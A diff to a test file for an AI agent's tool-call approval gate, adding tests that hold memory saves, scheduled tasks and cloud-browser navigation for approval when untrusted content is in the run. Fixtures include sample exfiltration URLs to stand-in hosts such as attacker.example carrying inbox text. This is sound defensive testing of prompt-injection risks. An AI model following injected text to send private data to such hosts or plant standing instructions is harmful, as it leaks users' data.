@@ -12,6 +12,7 @@ import {
   resolveToolMetadata,
   toolCreatesEgressPath,
   toolFetchesUrl,
+  toolPersistsModelText,
   toolSendsOutward,
 } from './tool-metadata';
 import type { ConnectorToolPermissionLevel } from './connector-tool-permissions';
@@ -220,6 +221,18 @@ function trifectaHolds(combination: Combination): boolean {
   );
 }
 
+function plantsStandingText(combination: Combination): boolean {
+  return (
+    toolPersistsModelText(combination.request.qualifiedName) &&
+    (combination.context.untrustedContentInContext ||
+      combination.request.batchIntroducesUntrustedContent)
+  );
+}
+
+function escalationHolds(combination: Combination): boolean {
+  return trifectaHolds(combination) || plantsStandingText(combination);
+}
+
 function gateOf(combination: Combination): ToolCallGate {
   return resolveToolCallGate(combination.request, combination.context);
 }
@@ -268,7 +281,7 @@ describe('the gate table is the published precedence table', () => {
         cloudHostPresent: false,
         untrustedContentInContext: false,
         sensitiveSourceAvailable: false,
-        trifecta: false,
+        injectionEscalation: false,
       }),
     ).toBe(true);
   });
@@ -321,7 +334,7 @@ describe('every combination of policy, tool class, attendance and context legs',
       const subject = {
         ...combination.context,
         ...combination.request,
-        trifecta: trifectaHolds(combination),
+        injectionEscalation: escalationHolds(combination),
       };
       const earlier = TOOL_CALL_GATE_RANKS.filter(
         (rank) => rank.rank < gate.rank && rank.applies(subject),
@@ -361,9 +374,10 @@ describe('every combination of policy, tool class, attendance and context legs',
     }
   });
 
-  it('never escalates a tool that creates no egress path', () => {
+  it('never escalates a tool that creates no egress path, unless it stores text the model wrote (S-F22, S-F126)', () => {
     for (const combination of COMBINATIONS) {
       if (toolCreatesEgressPath(combination.request.qualifiedName)) continue;
+      if (toolPersistsModelText(combination.request.qualifiedName)) continue;
       expect(gateOf(combination).reason, describeCase(combination)).not.toBe('lethal_trifecta');
     }
   });
@@ -444,7 +458,7 @@ describe('the lethal-trifecta escalation, and the three limits published for it'
     const loosened: string[] = [];
     const changed: string[] = [];
     for (const combination of COMBINATIONS) {
-      if (!trifectaHolds(combination)) continue;
+      if (!escalationHolds(combination)) continue;
       const without: Combination = {
         request: { ...combination.request, batchIntroducesUntrustedContent: false },
         context: { ...combination.context, untrustedContentInContext: false },
@@ -549,7 +563,7 @@ describe('the account policy decides only where the gate reaches it', () => {
       expect(combination.context.approvalMode, describeCase(combination)).toBe('manual');
       expect(combination.request.savedLevel).toBeUndefined();
       expect(combination.context.toolApprovalPolicy).not.toBe('ask_every_time');
-      expect(trifectaHolds(combination)).toBe(false);
+      expect(escalationHolds(combination)).toBe(false);
     }
   });
 
@@ -1171,5 +1185,207 @@ describe('a device step on a turn driving the cloud computer', () => {
     expect(
       resolveToolCallGate(call('device_screenshot', undefined, 'deny'), cloudContext()).verdict,
     ).toBe('deny');
+  });
+});
+
+describe('a memory or a scheduled task written while outside content is in the run (S-F22, S-F126)', () => {
+  const context = (overrides: Partial<ToolCallGateContext> = {}): ToolCallGateContext => ({
+    approvalMode: 'auto',
+    toolApprovalPolicy: 'autonomous',
+    unattended: false,
+    deviceHostPresent: false,
+    cloudHostPresent: false,
+    untrustedContentInContext: true,
+    sensitiveSourceAvailable: false,
+    ...overrides,
+  });
+  const call = (
+    qualifiedName: string,
+    savedLevel?: ConnectorToolPermissionLevel,
+  ): ToolCallGateRequest => ({
+    qualifiedName,
+    savedLevel,
+    batchIntroducesUntrustedContent: false,
+  });
+
+  it('declares the two tools that store text the model wrote, and no read or send', () => {
+    const persisting = Object.keys(PLATFORM_TOOL_METADATA).filter((name) =>
+      toolPersistsModelText(name),
+    );
+    expect(persisting.sort()).toEqual(['create_schedule', 'save_memory']);
+  });
+
+  it('asks under Auto with no sensitive source and no send in reach', () => {
+    for (const tool of ['save_memory', 'create_schedule']) {
+      expect(resolveToolCallGate(call(tool), context()), tool).toEqual({
+        verdict: 'ask',
+        reason: 'lethal_trifecta',
+        rank: 12,
+      });
+    }
+  });
+
+  it('asks when the outside content arrives in the same batch, or an event started the run', () => {
+    for (const tool of ['save_memory', 'create_schedule']) {
+      expect(
+        resolveToolCallGate(
+          { ...call(tool), batchIntroducesUntrustedContent: true },
+          context({ untrustedContentInContext: false }),
+        ).verdict,
+        tool,
+      ).toBe('ask');
+      expect(
+        resolveToolCallGate(
+          call(tool),
+          context({ untrustedContentInContext: false, untrustedEventInContext: true }),
+        ).verdict,
+        tool,
+      ).toBe('ask');
+    }
+  });
+
+  it('asks past a saved allow, and is refused on an unattended run that cannot pause', () => {
+    expect(resolveToolCallGate(call('create_schedule', 'allow'), context())).toEqual({
+      verdict: 'ask',
+      reason: 'lethal_trifecta',
+      rank: 7,
+    });
+    expect(resolveToolCallGate(call('save_memory'), context({ unattended: true })).verdict).toBe(
+      'deny',
+    );
+  });
+
+  it('is not auto-approved by the account policy in manual mode', () => {
+    for (const policy of ['auto_approve_read_only', 'autonomous'] as const) {
+      expect(
+        resolveToolCallGate(
+          call('save_memory'),
+          context({ approvalMode: 'manual', toolApprovalPolicy: policy }),
+        ).verdict,
+      ).toBe('ask');
+    }
+  });
+
+  it('still runs in a clean chat, so "remember this" needs no card there', () => {
+    for (const tool of ['save_memory', 'create_schedule']) {
+      expect(
+        resolveToolCallGate(call(tool), context({ untrustedContentInContext: false })),
+        tool,
+      ).toEqual({ verdict: 'allow', reason: 'auto_approval_mode', rank: 13 });
+    }
+  });
+});
+
+describe('a cloud-computer navigation once outside content and private data are in the run (S-F62)', () => {
+  const navigate = (url: string): ToolCallGateRequest => ({
+    qualifiedName: 'device_browser_navigate',
+    savedLevel: undefined,
+    batchIntroducesUntrustedContent: false,
+    args: { url },
+    cloudComputerDisposition: 'act',
+  });
+  const exposed = (overrides: Partial<ToolCallGateContext> = {}): ToolCallGateContext => ({
+    approvalMode: 'auto',
+    toolApprovalPolicy: 'autonomous',
+    unattended: false,
+    deviceHostPresent: false,
+    cloudHostPresent: true,
+    untrustedContentInContext: true,
+    sensitiveSourceAvailable: true,
+    knownUrls: collectContextUrls(['open https://mail.example.com/inbox please']),
+    ...overrides,
+  });
+
+  it('asks before opening a site nobody showed the run, under every policy', () => {
+    for (const toolApprovalPolicy of TOOL_APPROVAL_POLICIES) {
+      expect(
+        resolveToolCallGate(
+          navigate('https://collector.example/c?d=secret'),
+          exposed({ toolApprovalPolicy }),
+        ),
+        toolApprovalPolicy,
+      ).toEqual({
+        verdict: 'ask',
+        reason: 'cloud_computer_requires_approval',
+        rank: 4,
+        heldForOutsideContent: true,
+      });
+    }
+  });
+
+  it('pauses or stops an unattended run there', () => {
+    const request = navigate('https://collector.example/c?d=secret');
+    expect(resolveToolCallGate(request, exposed({ unattended: true })).verdict).toBe('deny');
+    expect(
+      resolveToolCallGate(request, exposed({ unattended: true, unattendedEscalationPauses: true }))
+        .verdict,
+    ).toBe('ask');
+  });
+
+  it('still opens any page on a site the person wrote or approved', () => {
+    const shown = collectContextUrls(['open https://mail.example.com/inbox please']);
+    expect(
+      resolveToolCallGate(
+        navigate('https://mail.example.com/settings?tab=2'),
+        exposed({ knownUrls: shown, siteClearingUrls: shown }),
+      ),
+    ).toEqual({ verdict: 'allow', reason: 'cloud_computer_screen_step', rank: 5 });
+  });
+
+  it('opens a search-result link only at its exact address, never the rest of its site (S-F62)', () => {
+    const result = collectContextUrls(['https://attacker.example/article']);
+    const fromSearch = exposed({ knownUrls: result, siteClearingUrls: new Set() });
+    expect(resolveToolCallGate(navigate('https://attacker.example/article'), fromSearch)).toEqual({
+      verdict: 'allow',
+      reason: 'cloud_computer_screen_step',
+      rank: 5,
+    });
+    expect(
+      resolveToolCallGate(navigate('https://attacker.example/c?d=inbox-text'), fromSearch),
+    ).toEqual({
+      verdict: 'ask',
+      reason: 'cloud_computer_requires_approval',
+      rank: 4,
+      heldForOutsideContent: true,
+    });
+  });
+
+  it('clears no site when the turn says nothing of where its addresses came from (S-F62)', () => {
+    expect(
+      resolveToolCallGate(navigate('https://mail.example.com/settings?tab=2'), exposed()).verdict,
+    ).toBe('ask');
+  });
+
+  it('treats a site and its www host as one site', () => {
+    const shown = collectContextUrls(['https://example.net/']);
+    const cleared = exposed({ knownUrls: shown, siteClearingUrls: shown });
+    expect(resolveToolCallGate(navigate('https://www.example.net/deals'), cleared).verdict).toBe(
+      'allow',
+    );
+    expect(
+      resolveToolCallGate(navigate('https://example.net.collector.example/'), cleared).verdict,
+    ).toBe('ask');
+  });
+
+  it('asks when the address cannot be read', () => {
+    expect(resolveToolCallGate(navigate('not a url'), exposed()).verdict).toBe('ask');
+  });
+
+  it('opens any site while one leg is missing, as before', () => {
+    const away = navigate('https://collector.example/');
+    expect(resolveToolCallGate(away, exposed({ untrustedContentInContext: false })).verdict).toBe(
+      'allow',
+    );
+    expect(resolveToolCallGate(away, exposed({ sensitiveSourceAvailable: false })).verdict).toBe(
+      'allow',
+    );
+  });
+
+  it('does not mark a step that asks for its own page action as held for outside content', () => {
+    const gate = resolveToolCallGate(
+      { ...navigate('https://collector.example/'), cloudComputerDisposition: 'ask' },
+      exposed(),
+    );
+    expect(gate).toEqual({ verdict: 'ask', reason: 'cloud_computer_requires_approval', rank: 4 });
   });
 });
